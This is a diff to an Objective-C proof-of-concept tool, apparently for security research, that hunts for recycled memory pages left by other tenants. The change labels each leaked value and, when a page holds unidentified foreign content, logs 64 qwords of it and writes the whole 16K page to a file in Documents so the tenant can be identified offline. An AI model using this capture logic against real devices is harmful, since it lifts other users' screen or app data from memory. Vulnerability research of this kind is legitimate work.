@@ -58,7 +58,7 @@
 #import <unistd.h>
 extern char **environ;
 
-#define P194_BUILD   @"p194-zombiehunt-v9-zerolabel"
+#define P194_BUILD   @"p194-zombiehunt-v10-proofdump"
 #define P194_ATTEMPTS 3
 #define P194_SECONDS  10
 #define P194_RACERS    4
@@ -375,16 +375,47 @@ static pid_t p194_spawn_guest(void) {
         }
         if (live && b2 == fb) {
             L(@"  discriminated: SAME-OBJECT RECYCLE (fresh base == captured base)");
-            L(@"  v6: the stable divergent content at capture (what was actually in the page):");
-            for (int k = 0; k < 8; k++)
-                L([NSString stringWithFormat:@"    +0x%02x 0x%016llx%@", k * 8,
+            L(@"  the stable divergent content at capture (first 8 of the page):");
+            int anyForeign = 0;
+            for (int k = 0; k < 8; k++) {
+                int lab = foreignDump[k] == 0 ? 1 :
+                          p194_band(foreignDump[k]) ? 2 :
+                          foreignDump[k] == P194_MARKER ? 3 :
+                          ((foreignDump[k] >> 48) == 0xc193) ? 4 :
+                          ((foreignDump[k] >> 48) == 0xc194) ? 5 : 0;
+                if (lab == 0) anyForeign = 1;
+                L([NSString stringWithFormat:@"    +0x%02x 0x%016llx %@", k * 8,
                    (unsigned long long)foreignDump[k],
-                   foreignDump[k] == 0 ? @"   <-- zero (fill gap / fresh page — the benign artifact)" :
-                   p194_band(foreignDump[k]) ? @"   <-- kernel-band" :
-                   (foreignDump[k] == P194_MARKER) ? @"   <-- OUR OWN leftover marker" :
-                   ((foreignDump[k] >> 48) == 0xc193) ? @"   <-- p193-family TRACER (previous tap, same task)" :
-                   ((foreignDump[k] >> 48) == 0xc194) ? @"   <-- p194-family magic (unexpected here)" :
-                   @"   <-- UNLABELED — potential foreign tenant content"]);
+                   lab == 0 ? @"   <-- UNLABELED — potential foreign tenant content" :
+                   lab == 1 ? @"   <-- zero (fill gap)" :
+                   lab == 2 ? @"   <-- kernel-band" :
+                   lab == 3 ? @"   <-- OUR leftover marker" :
+                   lab == 4 ? @"   <-- p193-family tracer" :
+                   @"   <-- p194-family magic"]);
+            }
+            if (anyForeign) {
+                /* v10 PROOF DUMP: foreign content deserves the whole page —
+                   64 qwords in the log + the full 16K to a sidecar bin for
+                   offline identification (recognizable tiles/UI/text would
+                   attribute the tenant; pixel structure alone is evidence). */
+                L(@"  *** FOREIGN CONTENT — proof dump (64 qwords + full page sidecar) ***");
+                uint64_t wide[64];
+                volatile uint64_t *wp = (volatile uint64_t *)fb;
+                for (int k = 0; k < 64; k++) wide[k] = wp[k];
+                for (int k = 0; k < 64; k += 4)
+                    L([NSString stringWithFormat:@"    +0x%03x  %016llx %016llx %016llx %016llx",
+                       k * 8, (unsigned long long)wide[k], (unsigned long long)wide[k+1],
+                       (unsigned long long)wide[k+2], (unsigned long long)wide[k+3]]);
+                NSString *side = [docs stringByAppendingPathComponent:
+                    [NSString stringWithFormat:@"p194_capture_%u.bin", sid]];
+                int sfd = open(side.UTF8String, O_CREAT | O_WRONLY | O_TRUNC, 0644);
+                if (sfd >= 0) {
+                    ssize_t w = write(sfd, fb, 0x4000);
+                    fcntl(sfd, F_FULLFSYNC); close(sfd);
+                    L([NSString stringWithFormat:@"  full 0x4000 page -> Documents/p194_capture_%u.bin (%ld bytes)",
+                       sid, (long)w]);
+                }
+            }
             CFRelease(f);
             continue;
         }
